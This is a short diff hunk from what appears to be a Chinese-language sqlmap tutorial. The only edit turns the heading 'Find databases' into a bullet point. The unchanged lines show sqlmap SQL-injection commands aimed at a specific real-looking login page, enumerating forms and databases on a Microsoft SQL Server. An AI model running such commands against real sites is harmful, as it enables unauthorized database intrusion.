@@ -40,7 +40,7 @@ sqlmap -u http://vip.fj0730.cn/login.asp --forms
 
 比如数据库是：Microsoft SQL Server，也就是mssql；
 
-### 2、查找数据库
+* 2、查找数据库
 
 ```
 sqlmap -u http://vip.fj0730.cn/login.asp --forms --dbs
